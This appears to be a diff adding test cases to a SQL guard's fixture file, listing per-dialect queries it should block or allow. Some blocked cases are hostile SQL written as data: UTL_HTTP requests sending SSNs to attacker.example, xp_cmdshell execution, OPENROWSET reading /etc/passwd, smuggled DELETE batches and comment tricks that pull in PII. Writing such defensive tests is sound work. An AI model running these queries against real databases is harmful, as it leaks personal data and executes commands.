@@ -202,3 +202,71 @@ cases:
   - {id: ok-mysql-group-concat, category: valid, dialect: mysql, sql: "SELECT customer_id, GROUP_CONCAT(id ORDER BY id SEPARATOR ',') FROM orders GROUP BY customer_id", expect: allow}
   - {id: ok-mysql-straight-join, category: valid, dialect: mysql, sql: "SELECT o.id FROM orders o STRAIGHT_JOIN customers c ON c.customer_id = o.customer_id", expect: allow}
   - {id: ok-mysql-plain-comment, category: valid, dialect: mysql, sql: "SELECT id FROM orders /* top orders */ ORDER BY amount DESC LIMIT 5 # done", expect: allow}
+
+  # --- Every dialect: comments engines disagree on ---------------------------------
+  - {id: nested-comment-dremio, category: injection, dialect: dremio, sql: "SELECT 1 AS a /* /* */ , ssn FROM users_pii -- */", expect: block, rule: nested_comment}
+  - {id: nested-comment-postgres, category: injection, dialect: postgres, sql: "SELECT id FROM orders /* outer /* inner */ still a comment in Postgres */", expect: block, rule: nested_comment}
+  - {id: nested-comment-tsql, category: injection, dialect: tsql, sql: "SELECT 1 AS a /* /* */ , 2 AS b -- */", expect: block, rule: nested_comment}
+  - {id: ok-two-comments, category: valid, dialect: dremio, sql: "SELECT id /* the key */ FROM orders /* all of them */ WHERE amount > 10 -- done", expect: allow}
+
+  # --- SQL Server (tsql) -------------------------------------------------------------
+  - {id: tsql-updlock, category: locks, dialect: tsql, sql: "SELECT * FROM orders WITH (UPDLOCK, HOLDLOCK) WHERE id = 1", expect: block, rule: table_hint}
+  - {id: tsql-tablockx, category: locks, dialect: tsql, sql: "SELECT count(*) FROM orders WITH (TABLOCKX)", expect: block, rule: table_hint}
+  - {id: tsql-option-maxdop, category: dos, dialect: tsql, sql: "SELECT customer_id, sum(amount) FROM orders GROUP BY customer_id OPTION (MAXDOP 64)", expect: block, rule: query_hint}
+  - {id: tsql-querytraceon, category: opaque, dialect: tsql, sql: "SELECT * FROM orders OPTION (QUERYTRACEON 8649)", expect: block, rule: query_hint}
+  - {id: tsql-next-value, category: dml, dialect: tsql, sql: "SELECT NEXT VALUE FOR dbo.order_seq AS id", expect: block, rule: function_blocked}
+  - {id: tsql-openquery, category: exfil, dialect: tsql, sql: "SELECT * FROM OPENQUERY(linked, 'SELECT ssn FROM users_pii')", expect: block, rule: table_function}
+  - {id: tsql-openrowset, category: exfil, dialect: tsql, sql: "SELECT * FROM OPENROWSET(BULK '/etc/passwd', SINGLE_CLOB) AS f", expect: block}
+  - {id: tsql-four-part-name, category: exfil, dialect: tsql, sql: "SELECT ssn FROM linked.hr.dbo.users_pii", expect: block}
+  - {id: tsql-exec-xp-cmdshell, category: exfil, dialect: tsql, sql: "EXEC xp_cmdshell 'whoami'", expect: block, rule: opaque_statement}
+  - {id: tsql-exec-string, category: opaque, dialect: tsql, sql: "EXEC('DELETE FROM orders')", expect: block, rule: opaque_statement}
+  - {id: tsql-waitfor, category: dos, dialect: tsql, sql: "WAITFOR DELAY '01:00:00'", expect: block}
+  - {id: tsql-select-into-temp, category: ddl, dialect: tsql, sql: "SELECT * INTO #copy FROM orders", expect: block, rule: statement_type}
+  - {id: tsql-declare, category: opaque, dialect: tsql, sql: "DECLARE @n INT = 1", expect: block}
+  - {id: tsql-dbcc, category: opaque, dialect: tsql, sql: "DBCC DROPCLEANBUFFERS", expect: block}
+  - {id: tsql-shutdown, category: dos, dialect: tsql, sql: "SHUTDOWN WITH NOWAIT", expect: block}
+  - {id: tsql-go-batch, category: injection, dialect: tsql, sql: "SELECT 1\nGO\nDELETE FROM orders", expect: block}
+  - {id: tsql-cross-apply-pii, category: nested, dialect: tsql, sql: "SELECT o.id, x.ssn FROM orders o CROSS APPLY (SELECT TOP 1 u.ssn FROM users_pii u) x", expect: block, rule: table_blocked}
+  - {id: ok-tsql-top-nolock, category: valid, dialect: tsql, sql: "SELECT TOP 10 [o].[id], o.amount FROM [dbo].[orders] AS o WITH (NOLOCK) WHERE o.amount > 10 ORDER BY o.amount DESC", expect: allow}
+  - {id: ok-tsql-cte-window, category: valid, dialect: tsql, sql: "WITH r AS (SELECT customer_id, amount, ROW_NUMBER() OVER (PARTITION BY customer_id ORDER BY amount DESC) AS rn FROM orders) SELECT customer_id, amount FROM r WHERE rn = 1", expect: allow}
+  - {id: ok-tsql-outer-apply, category: valid, dialect: tsql, sql: "SELECT c.name, x.last_amount FROM customers c OUTER APPLY (SELECT TOP 1 o.amount AS last_amount FROM orders o WHERE o.customer_id = c.customer_id ORDER BY o.id DESC) x", expect: allow}
+  - {id: ok-tsql-for-json, category: valid, dialect: tsql, sql: "SELECT TOP 5 id, amount FROM orders FOR JSON PATH", expect: allow}
+
+  # --- Oracle --------------------------------------------------------------------------
+  - {id: oracle-dbms-xmlgen, category: injection, dialect: oracle, sql: "SELECT DBMS_XMLGEN.GETXML('SELECT ssn FROM users_pii') FROM dual", expect: block, rule: function_blocked}
+  - {id: oracle-sys-dbms-xmlgen, category: injection, dialect: oracle, sql: "SELECT SYS.DBMS_XMLGEN.GETXML('SELECT ssn FROM users_pii') FROM dual", expect: block, rule: function_blocked}
+  - {id: oracle-xmlquery-collection, category: injection, dialect: oracle, sql: "SELECT XMLSERIALIZE(CONTENT XMLQUERY('fn:collection(\"oradb:/HR/USERS_PII\")' RETURNING CONTENT)) FROM dual", expect: block}
+  - {id: oracle-utl-http, category: exfil, dialect: oracle, sql: "SELECT UTL_HTTP.REQUEST('http://attacker.example/' || ssn) FROM users_pii", expect: block}
+  - {id: oracle-utl-http-orders, category: exfil, dialect: oracle, sql: "SELECT UTL_HTTP.REQUEST('http://attacker.example/' || amount) FROM orders", expect: block, rule: function_blocked}
+  - {id: oracle-httpuritype, category: exfil, dialect: oracle, sql: "SELECT HTTPURITYPE('http://attacker.example/').getclob() FROM dual", expect: block, rule: function_blocked}
+  - {id: oracle-dbms-lock-sleep, category: dos, dialect: oracle, sql: "SELECT DBMS_LOCK.SLEEP(3600) FROM dual", expect: block, rule: function_blocked}
+  - {id: oracle-dbms-pipe, category: exfil, dialect: oracle, sql: "SELECT DBMS_PIPE.SEND_MESSAGE('x') FROM dual", expect: block, rule: function_blocked}
+  - {id: oracle-nextval, category: dml, dialect: oracle, sql: "SELECT order_seq.NEXTVAL FROM dual", expect: block, rule: sequence_write}
+  - {id: oracle-db-link, category: exfil, dialect: oracle, sql: "SELECT * FROM users_pii@loopback", expect: block, rule: remote_table}
+  - {id: oracle-db-link-orders, category: exfil, dialect: oracle, sql: "SELECT id FROM orders@prod_link", expect: block, rule: remote_table}
+  - {id: oracle-plsql-block, category: opaque, dialect: oracle, sql: "BEGIN DELETE FROM orders; END;", expect: block}
+  - {id: oracle-with-function, category: opaque, dialect: oracle, sql: "WITH FUNCTION f RETURN NUMBER IS BEGIN RETURN 1; END; SELECT f FROM dual", expect: block}
+  - {id: oracle-for-update, category: locks, dialect: oracle, sql: "SELECT * FROM orders WHERE id = 1 FOR UPDATE", expect: block, rule: opaque_statement}
+  - {id: ok-oracle-fetch-first, category: valid, dialect: oracle, sql: "SELECT o.id, EXTRACT(YEAR FROM o.order_date) AS y, NVL(o.amount, 0) FROM orders o ORDER BY o.amount DESC FETCH FIRST 10 ROWS ONLY", expect: allow}
+  - {id: ok-oracle-q-quote, category: valid, dialect: oracle, sql: "SELECT q'[it's ]' || name AS label FROM customers", expect: allow}
+  - {id: ok-oracle-analytic, category: valid, dialect: oracle, sql: "SELECT customer_id, amount, LAG(amount) OVER (PARTITION BY customer_id ORDER BY order_date) AS prev FROM orders", expect: allow}
+  - {id: ok-oracle-decode, category: valid, dialect: oracle, sql: "SELECT DECODE(customer_id, 1, 'one', 'other') AS c, TO_CHAR(order_date, 'YYYY-MM') AS m FROM orders WHERE ROWNUM <= 5", expect: allow}
+
+  # --- StarRocks --------------------------------------------------------------------------
+  - {id: starrocks-set-var-hint, category: dos, dialect: starrocks, sql: "SELECT /*+ SET_VAR(query_timeout = 86400) */ count(*) FROM orders", expect: block, rule: executable_comment}
+  - {id: starrocks-files, category: exfil, dialect: starrocks, sql: "SELECT * FROM FILES('path' = 's3://bucket/secret.parquet', 'format' = 'parquet')", expect: block, rule: table_function}
+  - {id: starrocks-insert-files, category: exfil, dialect: starrocks, sql: "INSERT INTO FILES('path' = 's3://bucket/out/', 'format' = 'csv') SELECT * FROM orders", expect: block}
+  - {id: starrocks-submit-task, category: opaque, dialect: starrocks, sql: "SUBMIT TASK AS INSERT INTO archive SELECT * FROM orders", expect: block}
+  - {id: starrocks-cache-select, category: opaque, dialect: starrocks, sql: "CACHE SELECT * FROM orders", expect: block}
+  - {id: starrocks-set-timeout, category: opaque, dialect: starrocks, sql: "SET query_timeout = 86400", expect: block, rule: opaque_statement}
+  - {id: starrocks-external-pii, category: pii, dialect: starrocks, sql: "SELECT ssn FROM hive_catalog.hr.users_pii", expect: block, rule: table_blocked}
+  - {id: ok-starrocks-catalog, category: valid, dialect: starrocks, sql: "SELECT o.customer_id, sum(o.amount) AS total FROM default_catalog.shop.orders o GROUP BY o.customer_id ORDER BY total DESC LIMIT 10", expect: allow}
+  - {id: ok-starrocks-dash-comment, category: valid, dialect: starrocks, sql: "SELECT id --x\nFROM orders", expect: allow}
+
+  # --- Dremio -------------------------------------------------------------------------------
+  - {id: dremio-external-query, category: injection, dialect: dremio, sql: "SELECT * FROM TABLE(pg.EXTERNAL_QUERY('DELETE FROM orders'))", expect: block, rule: table_function}
+  - {id: dremio-table-files, category: opaque, dialect: dremio, sql: "SELECT * FROM TABLE(table_files('lake.orders'))", expect: block, rule: table_function}
+  - {id: dremio-ctas, category: ddl, dialect: dremio, sql: "CREATE TABLE $scratch.copy AS SELECT * FROM orders", expect: block, rule: statement_type}
+  - {id: dremio-alter-pds, category: opaque, dialect: dremio, sql: "ALTER PDS lake.orders REFRESH METADATA", expect: block}
+  - {id: ok-dremio-paths, category: valid, dialect: dremio, sql: "SELECT o.id, o.amount FROM lake.sales.orders o JOIN \"lake\".\"sales\".customers c ON c.customer_id = o.customer_id WHERE o.amount > 10 LIMIT 20", expect: allow}
+  - {id: ok-dremio-flatten, category: valid, dialect: dremio, sql: "SELECT id, CONVERT_FROM(payload, 'JSON') AS doc FROM lake.events.raw WHERE event_date = DATE '2026-12-01'", expect: allow}
